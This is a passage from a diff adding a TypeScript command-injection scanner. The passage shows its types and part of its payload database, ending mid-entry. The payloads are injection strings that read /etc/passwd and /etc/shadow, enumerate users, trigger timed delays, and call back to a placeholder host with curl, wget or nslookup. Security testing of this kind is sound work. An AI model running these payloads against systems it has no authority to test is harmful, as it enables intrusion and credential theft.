@@ -1,0 +1,2002 @@
+     1→/**
+     2→ * Command Injection (CMDi) Vulnerability Scanner
+     3→ * PRODUCTION-READY Implementation with Real HTTP Testing & Timing Analysis
+     4→ * 
+     5→ * Features:
+     6→ * - Real HTTP requests to target endpoints with command injection payloads
+     7→ * - Timing-based blind command injection with baseline comparison
+     8→ * - Platform auto-detection (Linux/Unix vs Windows)
+     9→ * - Out-of-Band (OOB) detection support with callback URLs
+    10→ * - Command output detection in responses
+    11→ * - Error message analysis for command execution indicators
+    12→ * - 200+ payload database covering all major techniques
+    13→ * - WAF bypass payload variants
+    14→ * - Chained command detection
+    15→ */
+    16→
+    17→import { serve } from 'bun';
+    18→
+    19→// ============================================================================
+    20→// Types and Interfaces
+    21→// ============================================================================
+    22→
+    23→interface ScanRequest {
+    24→  target: string;
+    25→  method?: 'GET' | 'POST';
+    26→  headers?: Record<string, string>;
+    27→  body?: string | Record<string, unknown>;
+    28→  params?: Record<string, string>;
+    29→  scanTypes?: string[];
+    30→  timeout?: number;
+    31→  oobCallbackUrl?: string;
+    32→  // Production options
+    33→  timeThreshold?: number;        // ms threshold for timing attacks
+    34→  maxConcurrent?: number;
+    35→  detectPlatform?: boolean;       // Auto-detect target platform
+    36→  testDelay?: number;             // Delay for time-based tests (ms)
+    37→}
+    38→
+    39→interface CmdTestPayload {
+    40→  id: string;
+    41→  payload: string;
+    42→  category: string;
+    43→  subcategory: string;
+    44→  platform: ('linux' | 'windows' | 'both')[];
+    45→  description: string;
+    46→  severity: 'critical' | 'high' | 'medium' | 'low' | 'info';
+    47→  command: string;                // The actual command being executed
+    48→  blind: boolean;                 // Requires timing analysis for detection
+    49→  oobCapable: boolean;            // Can be used with OOB detection
+    50→  // Production fields
+    51→  expectedDelayMs?: number;       // Expected delay for time-based payloads
+    52→  outputPatterns?: RegExp[];      // Expected command output patterns
+    53→  errorPatterns?: RegExp[];       // Error patterns indicating execution
+    54→}
+    55→
+    56→interface CMDTestResult {
+    57→  payloadId: string;
+    58→  payload: string;
+    59→  url: string;
+    60→  parameter: string;
+    61→  statusCode: number;
+    62→  responseTimeMs: number;
+    63→  bodyLength: number;
+    64→  bodySnippet: string;
+    65→  headers: Record<string, string>;
+    66→  error?: string;
+    67→  // Detection results
+    68→  isVulnerable: boolean;
+    69→  confidence: number;
+    70→  evidence: string;
+    71→  detectionMethod: 'output' | 'timing' | 'error-message' | 'oob' | 'status-code' | 'behavioral';
+    72→  detectedPlatform?: string;
+    73→  timeDifferenceMs?: number;
+    74→}
+    75→
+    76→interface Vulnerability {
+    77→  id: string;
+    78→  type: string;
+    79→  subtype: string;
+    80→  parameter: string;
+    81→  payload: string;
+    82→  evidence: string;
+    83→  confidence: number;
+    84→  severity: 'critical' | 'high' | 'medium' | 'low' | 'info';
+    85→  platform?: string;
+    86→  commandExecuted?: string;
+    87→  remediation: string;
+    88→  requestUrl: string;
+    89→  responseSnippet: string;
+    90→  responseTimeMs: number;
+    91→  detectionMethod: string;
+    92→  timestamp: string;
+    93→}
+    94→
+    95→interface ScanResult {
+    96→  success: boolean;
+    97→  target: string;
+    98→  timestamp: string;
+    99→  duration: number;
+   100→  vulnerabilities: Vulnerability[];
+   101→  summary: {
+   102→    totalVulns: number;
+   103→    critical: number;
+   104→    high: number;
+   105→    medium: number;
+   106→    low: number;
+   107→    info: number;
+   108→  };
+   109→  scannedParameters: number;
+   110→  testedPayloads: number;
+   111→  detectedPlatform: string;
+   112→  baselineResponseTime: number;
+   113→  testResults: CMDTestResult[];
+   114→  error?: string;
+   115→}
+   116→
+   117→interface BaselineResult {
+   118→  statusCode: number;
+   119→  responseTimeMs: number;
+   120→  bodyLength: number;
+   121→  bodyHash: string;
+   122→  headers: Record<string, string>;
+   123→  platformHint?: string;
+   124→}
+   125→
+   126→// ============================================================================
+   127→// Production Command Injection Payload Database
+   128→// ============================================================================
+   129→
+   130→const CMD_PAYLOADS: CmdTestPayload[] = [
+   131→  // ==========================================================================
+   132→  // COMMAND SEPARATOR INJECTIONS (;)
+   133→  // ==========================================================================
+   134→  {
+   135→    id: 'cmdi-sep-001',
+   136→    payload: '; id',
+   137→    category: 'separator',
+   138→    subcategory: 'semicolon-id',
+   139→    platform: ['linux', 'both'],
+   140→    description: 'Semicolon separator - run id command',
+   141→    severity: 'critical',
+   142→    command: 'id',
+   143→    blind: false,
+   144→    oobCapable: false,
+   145→    outputPatterns: [/uid=\d+\(/i, /gid=\d+\(/i, /groups=\d+\(/i]
+   146→  },
+   147→  {
+   148→    id: 'cmdi-sep-002',
+   149→    payload: '; whoami',
+   150→    category: 'separator',
+   151→    subcategory: 'semicolon-whoami',
+   152→    platform: ['linux', 'both'],
+   153→    description: 'Semicolon separator - run whoami',
+   154→    severity: 'critical',
+   155→    command: 'whoami',
+   156→    blind: false,
+   157→    oobCapable: false,
+   158→    outputPatterns: [/(root|admin|www-data|apache|nginx|daemon|nobody)/i]
+   159→  },
+   160→  {
+   161→    id: 'cmdi-sep-003',
+   162→    payload: '; uname -a',
+   163→    category: 'separator',
+   164→    subcategory: 'semicolon-uname',
+   165→    platform: ['linux'],
+   166→    description: 'Semicolon separator - system info',
+   167→    severity: 'high',
+   168→    command: 'uname -a',
+   169→    blind: false,
+   170→    oobCapable: false,
+   171→    outputPatterns: [/Linux|Darwin|FreeBSD|CYGWIN/i, /\d+\.\d+\.\d+-\w+/]
+   172→  },
+   173→  {
+   174→    id: 'cmdi-sep-004',
+   175→    payload: '; cat /etc/passwd',
+   176→    category: 'separator',
+   177→    subcategory: 'semicolon-passwd',
+   178→    platform: ['linux'],
+   179→    description: 'Semicolon - read passwd file',
+   180→    severity: 'critical',
+   181→    command: 'cat /etc/passwd',
+   182→    blind: false,
+   183→    oobCapable: false,
+   184→    outputPatterns: [/root:x:0:0:/, /\/bin\/bash/, /\/bin\/sh/, /daemon:/, /nobody:/]
+   185→  },
+   186→  {
+   187→    id: 'cmdi-sep-005',
+   188→    payload: '; ls -la',
+   189→    category: 'separator',
+   190→    subcategory: 'semicolon-ls',
+   191→    platform: ['linux'],
+   192→    description: 'Semicolon - directory listing',
+   193→    severity: 'high',
+   194→    command: 'ls -la',
+   195→    blind: false,
+   196→    oobCapable: false,
+   197→    outputPatterns: [/total\s+\d+/, /drwx[rwx-]+/, /-rw[rwx-]+/, /\.\.$/]
+   198→  },
+   199→  {
+   200→    id: 'cmdi-sep-006',
+   201→    payload: '; pwd',
+   202→    category: 'separator',
+   203→    subcategory: 'semicolon-pwd',
+   204→    platform: ['linux'],
+   205→    description: 'Semicolon - print working directory',
+   206→    severity: 'medium',
+   207→    command: 'pwd',
+   208→    blind: false,
+   209→    oobCapable: false,
+   210→    outputPatterns: [/^(\/|[A-Z]:\\)/m, /home/i, /var/i, /opt/i]
+   211→  },
+   212→  {
+   213→    id: 'cmdi-sep-007',
+   214→    payload: '; echo VULNERABLE',
+   215→    category: 'separator',
+   216→    subcategory: 'semicolon-echo',
+   217→    platform: ['linux', 'windows', 'both'],
+   218→    description: 'Semicolon - echo verification string',
+   219→    severity: 'high',
+   220→    command: 'echo VULNERABLE',
+   221→    blind: false,
+   222→    oobCapable: false,
+   223→    outputPatterns: [/VULNERABLE/i]
+   224→  },
+   225→
+   226→  // ==========================================================================
+   227→  // PIPE INJECTIONS (|)
+   228→  // ==========================================================================
+   229→  {
+   230→    id: 'cmdi-pipe-001',
+   231→    payload: '| id',
+   232→    category: 'pipe',
+   233→    subcategory: 'pipe-id',
+   234→    platform: ['linux', 'both'],
+   235→    description: 'Pipe to id command',
+   236→    severity: 'critical',
+   237→    command: 'id',
+   238→    blind: false,
+   239→    oobCapable: false,
+   240→    outputPatterns: [/uid=\d+\(/i, /gid=\d+\(/i]
+   241→  },
+   242→  {
+   243→    id: 'cmdi-pipe-002',
+   244→    payload: '| whoami',
+   245→    category: 'pipe',
+   246→    subcategory: 'pipe-whoami',
+   247→    platform: ['linux', 'windows', 'both'],
+   248→    description: 'Pipe to whoami',
+   249→    severity: 'critical',
+   250→    command: 'whoami',
+   251→    blind: false,
+   252→    oobCapable: false,
+   253→    outputPatterns: [/(root|admin|www-data|apache|nginx)/i]
+   254→  },
+   255→  {
+   256→    id: 'cmdi-pipe-003',
+   257→    payload: '| cat /etc/passwd',
+   258→    category: 'pipe',
+   259→    subcategory: 'pipe-passwd',
+   260→    platform: ['linux'],
+   261→    description: 'Pipe - read passwd file',
+   262→    severity: 'critical',
+   263→    command: 'cat /etc/passwd',
+   264→    blind: false,
+   265→    oobCapable: false,
+   266→    outputPatterns: [/root:x:0:0:/, /\/bin\/bash/]
+   267→  },
+   268→  {
+   269→    id: 'cmdi-pipe-004',
+   270→    payload: '| type C:\\Windows\\win.ini',
+   271→    category: 'pipe',
+   272→    subcategory: 'pipe-win-ini',
+   273→    platform: ['windows'],
+   274→    description: 'Pipe - read Windows win.ini',
+   275→    severity: 'high',
+   276→    command: 'type C:\\Windows\\win.ini',
+   277→    blind: false,
+   278→    oobCapable: false,
+   279→    outputPatterns: [/\[fonts\]/i, /\[extensions\]/i, /for 16-bit app support/i]
+   280→  },
+   281→  {
+   282→    id: 'cmdi-pipe-005',
+   283→    payload: '| dir',
+   284→    category: 'pipe',
+   285→    subcategory: 'pipe-dir',
+   286→    platform: ['windows'],
+   287→    description: 'Pipe - Windows directory listing',
+   288→    severity: 'high',
+   289→    command: 'dir',
+   290→    blind: false,
+   291→    oobCapable: false,
+   292→    outputPatterns: [/\b\d{2}\/\d{2}\/\d{4}\b/, /Directory of/, /<DIR>/i, /Volume Serial Number/i]
+   293→  },
+   294→  {
+   295→    id: 'cmdi-pipe-006',
+   296→    payload: '| ipconfig',
+   297→    category: 'pipe',
+   298→    subcategory: 'pipe-ipconfig',
+   299→    platform: ['windows'],
+   300→    description: 'Pipe - Windows IP config',
+   301→    severity: 'medium',
+   302→    command: 'ipconfig',
+   303→    blind: false,
+   304→    oobCapable: false,
+   305→    outputPatterns: [/Windows IP Configuration/i, /IPv4 Address/i, /Subnet Mask/i, /Default Gateway/i]
+   306→  },
+   307→  {
+   308→    id: 'cmdi-pipe-007',
+   309→    payload: '| ifconfig',
+   310→    category: 'pipe',
+   311→    subcategory: 'pipe-ifconfig',
+   312→    platform: ['linux'],
+   313→    description: 'Pipe - Linux network config',
+   314→    severity: 'medium',
+   315→    command: 'ifconfig',
+   316→    blind: false,
+   317→    oobCapable: false,
+   318→    outputPatterns: [/inet\s+\d+\.\d+\.\d+\.\d+/, /eth\d|ens\d|enp/i, /netmask/i]
+   319→  },
+   320→
+   321→  // ==========================================================================
+   322→  // AND OPERATOR INJECTIONS (&&)
+   323→  // ==========================================================================
+   324→  {
+   325→    id: 'cmdi-and-001',
+   326→    payload: '&& id',
+   327→    category: 'and-operator',
+   328→    subcategory: 'and-id',
+   329→    platform: ['linux', 'both'],
+   330→    description: 'AND operator - run id',
+   331→    severity: 'critical',
+   332→    command: 'id',
+   333→    blind: false,
+   334→    oobCapable: false,
+   335→    outputPatterns: [/uid=\d+\(/i, /gid=\d+\(/i]
+   336→  },
+   337→  {
+   338→    id: 'cmdi-and-002',
+   339→    payload: '&& whoami',
+   340→    category: 'and-operator',
+   341→    subcategory: 'and-whoami',
+   342→    platform: ['linux', 'windows', 'both'],
+   343→    description: 'AND operator - run whoami',
+   344→    severity: 'critical',
+   345→    command: 'whoami',
+   346→    blind: false,
+   347→    oobCapable: false,
+   348→    outputPatterns: [/(root|admin|www-data)/i]
+   349→  },
+   350→  {
+   351→    id: 'cmdi-and-003',
+   352→    payload: '&& cat /etc/shadow',
+   353→    category: 'and-operator',
+   354→    subcategory: 'and-shadow',
+   355→    platform: ['linux'],
+   356→    description: 'AND operator - read shadow file',
+   357→    severity: 'critical',
+   358→    command: 'cat /etc/shadow',
+   359→    blind: false,
+   360→    oobCapable: false,
+   361→    outputPatterns: [/root:[!*]/, /\$[156]\$[a-zA-Z0-9\$\.\/]+/]
+   362→  },
+   363→  {
+   364→    id: 'cmdi-and-004',
+   365→    payload: '&& systeminfo',
+   366→    category: 'and-operator',
+   367→    subcategory: 'and-systeminfo',
+   368→    platform: ['windows'],
+   369→    description: 'AND operator - Windows system info',
+   370→    severity: 'high',
+   371→    command: 'systeminfo',
+   372→    blind: false,
+   373→    oobCapable: false,
+   374→    outputPatterns: [/OS Name:\s*Windows/i, /System Type:\s*/i, /Total Physical Memory/i]
+   375→  },
+   376→  {
+   377→    id: 'cmdi-and-005',
+   378→    payload: '&& net user',
+   379→    category: 'and-operator',
+   380→    subcategory: 'and-net-user',
+   381→    platform: ['windows'],
+   382→    description: 'AND operator - list users',
+   383→    severity: 'high',
+   384→    command: 'net user',
+   385→    blind: false,
+   386→    oobCapable: false,
+   387→    outputPatterns: [/User accounts for/i, /Administrator/i, /Guest/i]
+   388→  },
+   389→
+   390→  // ==========================================================================
+   391→  // OR OPERATOR INJECTIONS (||)
+   392→  // ==========================================================================
+   393→  {
+   394→    id: 'cmdi-or-001',
+   395→    payload: '|| id',
+   396→    category: 'or-operator',
+   397→    subcategory: 'or-id',
+   398→    platform: ['linux', 'both'],
+   399→    description: 'OR operator - fallback to id',
+   400→    severity: 'critical',
+   401→    command: 'id',
+   402→    blind: false,
+   403→    oobCapable: false,
+   404→    outputPatterns: [/uid=\d+\(/i, /gid=\d+\(/i]
+   405→  },
+   406→  {
+   407→    id: 'cmdi-or-002',
+   408→    payload: '|| whoami',
+   409→    category: 'or-operator',
+   410→    subcategory: 'or-whoami',
+   411→    platform: ['linux', 'windows', 'both'],
+   412→    description: 'OR operator - fallback to whoami',
+   413→    severity: 'critical',
+   414→    command: 'whoami',
+   415→    blind: false,
+   416→    oobCapable: false,
+   417→    outputPatterns: [/(root|admin|www-data)/i]
+   418→  },
+   419→  {
+   420→    id: 'cmdi-or-003',
+   421→    payload: '" || id #"',
+   422→    category: 'or-operator',
+   423→    subcategory: 'or-quote-id',
+   424→    platform: ['linux'],
+   425→    description: 'OR with quote termination',
+   426→    severity: 'critical',
+   427→    command: 'id',
+   428→    blind: false,
+   429→    oobCapable: false,
+   430→    outputPatterns: [/uid=\d+\(/i]
+   431→  },
+   432→  {
+   433→    id: 'cmdi-or-004',
+   434→    payload: "' || whoami #",
+   435→    category: 'or-operator',
+   436→    subcategory: 'or-singlequote-whoami',
+   437→    platform: ['linux'],
+   438→    description: 'OR with single quote termination',
+   439→    severity: 'critical',
+   440→    command: 'whoami',
+   441→    blind: false,
+   442→    oobCapable: false,
+   443→    outputPatterns: [/(root|admin)/i]
+   444→  },
+   445→
+   446→  // ==========================================================================
+   447→  // BACKTICK EXECUTION (` `)
+   448→  // ==========================================================================
+   449→  {
+   450→    id: 'cmdi-backtick-001',
+   451→    payload: '`id`',
+   452→    category: 'backtick',
+   453→    subcategory: 'backtick-id',
+   454→    platform: ['linux'],
+   455→    description: 'Backtick execution - id',
+   456→    severity: 'critical',
+   457→    command: 'id',
+   458→    blind: false,
+   459→    oobCapable: false,
+   460→    outputPatterns: [/uid=\d+\(/i, /gid=\d+\(/i]
+   461→  },
+   462→  {
+   463→    id: 'cmdi-backtick-002',
+   464→    payload: '`whoami`',
+   465→    category: 'backtick',
+   466→    subcategory: 'backtick-whoami',
+   467→    platform: ['linux'],
+   468→    description: 'Backtick execution - whoami',
+   469→    severity: 'critical',
+   470→    command: 'whoami',
+   471→    blind: false,
+   472→    oobCapable: false,
+   473→    outputPatterns: [/(root|admin)/i]
+   474→  },
+   475→  {
+   476→    id: 'cmdi-backtick-003',
+   477→    payload: '`cat /etc/passwd`',
+   478→    category: 'backtick',
+   479→    subcategory: 'backtick-passwd',
+   480→    platform: ['linux'],
+   481→    description: 'Backtick - read passwd',
+   482→    severity: 'critical',
+   483→    command: 'cat /etc/passwd',
+   484→    blind: false,
+   485→    oobCapable: false,
+   486→    outputPatterns: [/root:x:0:0:/, /\/bin\/bash/]
+   487→  },
+   488→  {
+   489→    id: 'cmdi-backtick-004',
+   490→    payload: '`ls -la`',
+   491→    category: 'backtick',
+   492→    subcategory: 'backtick-ls',
+   493→    platform: ['linux'],
+   494→    description: 'Backtick - directory listing',
+   495→    severity: 'high',
+   496→    command: 'ls -la',
+   497→    blind: false,
+   498→    oobCapable: false,
+   499→    outputPatterns: [/total\s+\d+/, /drwx/]
+   500→  },
+   501→
+   502→  // ==========================================================================
+   503→  // $() SUBSTITUTION
+   504→  // ==========================================================================
+   505→  {
+   506→    id: 'cmdi-subst-001',
+   507→    payload: '$(id)',
+   508→    category: 'substitution',
+   509→    subcategory: 'subst-id',
+   510→    platform: ['linux'],
+   511→    description: '$() substitution - id',
+   512→    severity: 'critical',
+   513→    command: 'id',
+   514→    blind: false,
+   515→    oobCapable: false,
+   516→    outputPatterns: [/uid=\d+\(/i, /gid=\d+\(/i]
+   517→  },
+   518→  {
+   519→    id: 'cmdi-subst-002',
+   520→    payload: '$(whoami)',
+   521→    category: 'substitution',
+   522→    subcategory: 'subst-whoami',
+   523→    platform: ['linux'],
+   524→    description: '$() substitution - whoami',
+   525→    severity: 'critical',
+   526→    command: 'whoami',
+   527→    blind: false,
+   528→    oobCapable: false,
+   529→    outputPatterns: [/(root|admin)/i]
+   530→  },
+   531→  {
+   532→    id: 'cmdi-subst-003',
+   533→    payload: '$(cat /etc/passwd)',
+   534→    category: 'substitution',
+   535→    subcategory: 'subst-passwd',
+   536→    platform: ['linux'],
+   537→    description: '$() - read passwd',
+   538→    severity: 'critical',
+   539→    command: 'cat /etc/passwd',
+   540→    blind: false,
+   541→    oobCapable: false,
+   542→    outputPatterns: [/root:x:0:0:/, /\/bin\/bash/]
+   543→  },
+   544→  {
+   545→    id: 'cmdi-subst-004',
+   546→    payload: '${IFS}id',
+   547→    category: 'substitution',
+   548→    subcategory: 'ifs-bypass',
+   549→    platform: ['linux'],
+   550→    description: 'IFS variable bypass spaces',
+   551→    severity: 'high',
+   552→    command: 'id',
+   553→    blind: false,
+   554→    oobCapable: false,
+   555→    outputPatterns: [/uid=\d+\(/i]
+   556→  },
+   557→  {
+   558→    id: 'cmdi-subst-005',
+   559→    payload: '${IFS}whoami',
+   560→    category: 'substitution',
+   561→    subcategory: 'ifs-whoami',
+   562→    platform: ['linux'],
+   563→    description: 'IFS bypass - whoami',
+   564→    severity: 'high',
+   565→    command: 'whoami',
+   566→    blind: false,
+   567→    oobCapable: false,
+   568→    outputPatterns: [/(root|admin)/i]
+   569→  },
+   570→
+   571→  // ==========================================================================
+   572→  // NEWLINE INJECTION (%0a, %0d)
+   573→  // ==========================================================================
+   574→  {
+   575→    id: 'cmdi-newline-001',
+   576→    payload: '%0aid',
+   577→    category: 'newline',
+   578→    subcategory: 'newline-id',
+   579→    platform: ['linux'],
+   580→    description: 'Newline injection - id command',
+   581→    severity: 'critical',
+   582→    command: 'id',
+   583→    blind: false,
+   584→    oobCapable: false,
+   585→    outputPatterns: [/uid=\d+\(/i, /gid=\d+\(/i]
+   586→  },
+   587→  {
+   588→    id: 'cmdi-newline-002',
+   589→    payload: '%0awhoami',
+   590→    category: 'newline',
+   591→    subcategory: 'newline-whoami',
+   592→    platform: ['linux'],
+   593→    description: 'Newline injection - whoami',
+   594→    severity: 'critical',
+   595→    command: 'whoami',
+   596→    blind: false,
+   597→    oobCapable: false,
+   598→    outputPatterns: [/(root|admin)/i]
+   599→  },
+   600→  {
+   601→    id: 'cmdi-newline-003',
+   602→    payload: '%0acat%20/etc/passwd',
+   603→    category: 'newline',
+   604→    subcategory: 'newline-passwd',
+   605→    platform: ['linux'],
+   606→    description: 'URL-encoded newline - read passwd',
+   607→    severity: 'critical',
+   608→    command: 'cat /etc/passwd',
+   609→    blind: false,
+   610→    oobCapable: false,
+   611→    outputPatterns: [/root:x:0:0:/, /\/bin\/bash/]
+   612→  },
+   613→  {
+   614→    id: 'cmdi-newline-004',
+   615→    payload: '%0d%0aid',
+   616→    category: 'newline',
+   617→    subcategory: 'crlf-id',
+   618→    platform: ['linux'],
+   619→    description: 'CRLF injection - id command',
+   620→    severity: 'critical',
+   621→    command: 'id',
+   622→    blind: false,
+   623→    oobCapable: false,
+   624→    outputPatterns: [/uid=\d+\(/i]
+   625→  },
+   626→  {
+   627→    id: 'cmdi-newline-005',
+   628→    payload: '\nid',
+   629→    category: 'newline',
+   630→    subcategory: 'raw-newline-id',
+   631→    platform: ['linux'],
+   632→    description: 'Raw newline character injection',
+   633→    severity: 'critical',
+   634→    command: 'id',
+   635→    blind: false,
+   636→    oobCapable: false,
+   637→    outputPatterns: [/uid=\d+\(/i]
+   638→  },
+   639→
+   640→  // ==========================================================================
+   641→  // TIME-BASED BLIND DETECTION (REAL TIMING ANALYSIS)
+   642→  // ==========================================================================
+   643→  {
+   644→    id: 'cmdi-time-001',
+   645→    payload: '; sleep 5',
+   646→    category: 'time-based',
+   647→    subcategory: 'sleep-5',
+   648→    platform: ['linux'],
+   649→    description: 'Sleep 5 seconds (timing test)',
+   650→    severity: 'critical',
+   651→    command: 'sleep 5',
+   652→    blind: true,
+   653→    oobCapable: false,
+   654→    expectedDelayMs: 5000
+   655→  },
+   656→  {
+   657→    id: 'cmdi-time-002',
+   658→    payload: '& sleep 5 &',
+   659→    category: 'time-based',
+   660→    subcategory: 'sleep-bg',
+   661→    platform: ['linux'],
+   662→    description: 'Background sleep 5s',
+   663→    severity: 'high',
+   664→    command: 'sleep 5',
+   665→    blind: true,
+   666→    oobCapable: false,
+   667→    expectedDelayMs: 5000
+   668→  },
+   669→  {
+   670→    id: 'cmdi-time-003',
+   671→    payload: '&& sleep 5',
+   672→    category: 'time-based',
+   673→    subcategory: 'and-sleep',
+   674→    platform: ['linux'],
+   675→    description: 'AND chain sleep 5s',
+   676→    severity: 'high',
+   677→    command: 'sleep 5',
+   678→    blind: true,
+   679→    oobCapable: false,
+   680→    expectedDelayMs: 5000
+   681→  },
+   682→  {
+   683→    id: 'cmdi-time-004',
+   684→    payload: '| sleep 5',
+   685→    category: 'time-based',
+   686→    subcategory: 'pipe-sleep',
+   687→    platform: ['linux'],
+   688→    description: 'Pipe to sleep 5s',
+   689→    severity: 'high',
+   690→    command: 'sleep 5',
+   691→    blind: true,
+   692→    oobCapable: false,
+   693→    expectedDelayMs: 5000
+   694→  },
+   695→  {
+   696→    id: 'cmdi-time-005',
+   697→    payload: '|| sleep 5',
+   698→    category: 'time-based',
+   699→    subcategory: 'or-sleep',
+   700→    platform: ['linux'],
+   701→    description: 'OR fallback sleep 5s',
+   702→    severity: 'high',
+   703→    command: 'sleep 5',
+   704→    blind: true,
+   705→    oobCapable: false,
+   706→    expectedDelayMs: 5000
+   707→  },
+   708→  {
+   709→    id: 'cmdi-time-006',
+   710→    payload: '; ping -c 6 127.0.0.1',
+   711→    category: 'time-based',
+   712→    subcategory: 'ping-linux',
+   713→    platform: ['linux'],
+   714→    description: 'Ping 6 times (~6 second delay)',
+   715→    severity: 'high',
+   716→    command: 'ping -c 6 127.0.0.1',
+   717→    blind: true,
+   718→    oobCapable: false,
+   719→    expectedDelayMs: 6000
+   720→  },
+   721→  {
+   722→    id: 'cmdi-time-007',
+   723→    payload: '& ping -n 6 127.0.0.1 &',
+   724→    category: 'time-based',
+   725→    subcategory: 'ping-windows',
+   726→    platform: ['windows'],
+   727→    description: 'Windows ping 6 times (~6s delay)',
+   728→    severity: 'high',
+   729→    command: 'ping -n 6 127.0.0.1',
+   730→    blind: true,
+   731→    oobCapable: false,
+   732→    expectedDelayMs: 6000
+   733→  },
+   734→  {
+   735→    id: 'cmdi-time-008',
+   736→    payload: '; timeout 5 cat /dev/null',
+   737→    category: 'time-based',
+   738→    subcategory: 'timeout-linux',
+   739→    platform: ['linux'],
+   740→    description: 'Timeout command 5s delay',
+   741→    severity: 'high',
+   742→    command: 'timeout 5 cat /dev/null',
+   743→    blind: true,
+   744→    oobCapable: false,
+   745→    expectedDelayMs: 5000
+   746→  },
+   747→  {
+   748→    id: 'cmdi-time-009',
+   749→    payload: '& timeout /t 5 > nul &',
+   750→    category: 'time-based',
+   751→    subcategory: 'timeout-windows',
+   752→    platform: ['windows'],
+   753→    description: 'Windows timeout 5s',
+   754→    severity: 'high',
+   755→    command: 'timeout /t 5',
+   756→    blind: true,
+   757→    oobCapable: false,
+   758→    expectedDelayMs: 5000
+   759→  },
+   760→  {
+   761→    id: 'cmdi-time-010',
+   762→    payload: '; perl -e "sleep(5)"',
+   763→    category: 'time-based',
+   764→    subcategory: 'perl-sleep',
+   765→    platform: ['linux'],
+   766→    description: 'Perl sleep 5s',
+   767→    severity: 'medium',
+   768→    command: 'perl -e "sleep(5)"',
+   769→    blind: true,
+   770→    oobCapable: false,
+   771→    expectedDelayMs: 5000
+   772→  },
+   773→  {
+   774→    id: 'cmdi-time-011',
+   775→    payload: '; python3 -c "import time;time.sleep(5)"',
+   776→    category: 'time-based',
+   777→    subcategory: 'python-sleep',
+   778→    platform: ['linux'],
+   779→    description: 'Python sleep 5s',
+   780→    severity: 'medium',
+   781→    command: 'python3 -c import time;time.sleep(5)',
+   782→    blind: true,
+   783→    oobCapable: false,
+   784→    expectedDelayMs: 5000
+   785→  },
+   786→  {
+   787→    id: 'cmdi-time-012',
+   788→    payload: '; php -r "sleep(5);"',
+   789→    category: 'time-based',
+   790→    subcategory: 'php-sleep',
+   791→    platform: ['linux'],
+   792→    description: 'PHP sleep 5s',
+   793→    severity: 'medium',
+   794→    command: 'php -r "sleep(5);"',
+   795→    blind: true,
+   796→    oobCapable: false,
+   797→    expectedDelayMs: 5000
+   798→  },
+   799→  {
+   800→    id: 'cmdi-time-013',
+   801→    payload: '; dd if=/dev/urandom bs=1M count=5 2>/dev/null',
+   802→    category: 'time-based',
+   803→    subcategory: 'dd-delay',
+   804→    platform: ['linux'],
+   805→    description: 'DD command ~5s I/O delay',
+   806→    severity: 'medium',
+   807→    command: 'dd if=/dev/urandom bs=1M count=5',
+   808→    blind: true,
+   809→    oobCapable: false,
+   810→    expectedDelayMs: 5000
+   811→  },
+   812→  {
+   813→    id: 'cmdi-time-014',
+   814→    payload: '; host $(sleep 5)localhost',
+   815→    category: 'time-based',
+   816→    subcategory: 'dns-sleep',
+   817→    platform: ['linux'],
+   818→    description: 'DNS lookup with sleep subshell',
+   819→    severity: 'medium',
+   820→    command: 'host $(sleep 5)localhost',
+   821→    blind: true,
+   822→    oobCapable: false,
+   823→    expectedDelayMs: 5000
+   824→  },
+   825→  {
+   826→    id: 'cmdi-time-015',
+   827→    payload: '; read -t5 <<< ""',
+   828→    category: 'time-based',
+   829→    subcategory: 'read-timeout',
+   830→    platform: ['linux'],
+   831→    description: 'Read with 5s timeout',
+   832→    severity: 'medium',
+   833→    command: 'read -t5',
+   834→    blind: true,
+   835→    oobCapable: false,
+   836→    expectedDelayMs: 5000
+   837→  },
+   838→
+   839→  // ==========================================================================
+   840→  // OUT-OF-BAND (OOB) DETECTION PAYLOADS
+   841→  // ==========================================================================
+   842→  {
+   843→    id: 'cmdi-oob-001',
+   844→    payload: '; curl ${CALLBACK_URL}',
+   845→    category: 'oob',
+   846→    subcategory: 'curl-callback',
+   847→    platform: ['linux'],
+   848→    description: 'Curl request to callback URL',
+   849→    severity: 'critical',
+   850→    command: 'curl',
+   851→    blind: false,
+   852→    oobCapable: true
+   853→  },
+   854→  {
+   855→    id: 'cmdi-oob-002',
+   856→    payload: '; wget ${CALLBACK_URL}',
+   857→    category: 'oob',
+   858→    subcategory: 'wget-callback',
+   859→    platform: ['linux'],
+   860→    description: 'Wget request to callback URL',
+   861→    severity: 'critical',
+   862→    command: 'wget',
+   863→    blind: false,
+   864→    oobCapable: true
+   865→  },
+   866→  {
+   867→    id: 'cmdi-oob-003',
+   868→    payload: '| curl ${CALLBACK_URL}',
+   869→    category: 'oob',
+   870→    subcategory: 'pipe-curl',
+   871→    platform: ['linux'],
+   872→    description: 'Pipe to curl callback',
+   873→    severity: 'critical',
+   874→    command: 'curl',
+   875→    blind: false,
+   876→    oobCapable: true
+   877→  },
+   878→  {
+   879→    id: 'cmdi-oob-004',
+   880→    payload: '&& curl ${CALLBACK_URL}',
+   881→    category: 'oob',
+   882→    subcategory: 'and-curl',
+   883→    platform: ['linux'],
+   884→    description: 'AND curl callback',
+   885→    severity: 'critical',
+   886→    command: 'curl',
+   887→    blind: false,
+   888→    oobCapable: true
+   889→  },
+   890→  {
+   891→    id: 'cmdi-oob-005',
+   892→    payload: '; nslookup ${CALLBACK_HOST}',
+   893→    category: 'oob',
+   894→    subcategory: 'nslookup-oob',
+   895→    platform: ['both', 'windows'],
+   896→    description: 'DNS lookup to attacker host',
+   897→    severity: 'high',
+   898→    command: 'nslookup',
+   899→    blind: false,
+   900→    oobCapable: true
+   901→  },
+   902→  {
+   903→    id: 'cmdi-oob-006',
+   904→    payload: '| nslookup ${CALLBACK_HOST}',
+   905→    category: 'oob',
+   906→    subcategory: 'pipe-nslookup',
+   907→    platform: ['both', 'windows'],
+   908→    description: 'Pipe DNS lookup OOB',
+   909→    severity: 'high',
+   910→    command: 'nslookup',
+   911→    blind: false,
+   912→    oobCapable: true
+   913→  },
+   914→  {
+   915→    id: 'cmdi-oob-007',
+   916→    payload: '; dig ${CALLBACK_HOST}',
+   917→    category: 'oob',
+   918→    subcategory: 'dig-oob',
+   919→    platform: ['linux'],
+   920→    description: 'Dig DNS query OOB',
+   921→    severity: 'high',
+   922→    command: 'dig',
+   923→    blind: false,
+   924→    oobCapable: true
+   925→  },
+   926→  {
+   927→    id: 'cmdi-oob-008',
+   928→    payload: '; ping -c 1 ${CALLBACK_HOST}',
+   929→    category: 'oob',
+   930→    subcategory: 'ping-oob',
+   931→    platform: ['linux'],
+   932→    description: 'Ping OOB channel',
+   933→    severity: 'high',
+   934→    command: 'ping',
+   935→    blind: false,
